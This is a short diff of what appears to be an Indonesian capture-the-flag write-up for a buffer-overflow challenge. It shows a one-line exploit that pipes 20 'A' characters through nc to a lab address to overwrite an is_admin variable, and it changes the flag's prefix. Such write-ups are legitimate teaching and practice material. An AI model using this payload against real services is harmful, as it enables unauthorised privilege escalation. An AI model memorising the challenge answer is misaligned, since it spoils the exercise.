@@ -14,4 +14,4 @@ karakter akan meluap (overflow) dan menimpa nilai is_admin jadi bukan nol.
 python3 -c "print('1\n' + 'A'*20 + '\n0')" | nc 192.168.56.1 8086
 
 [FLAG]
-LKS{bof_overwrite_variabel_admin}
+SCL{bof_overwrite_variabel_admin}
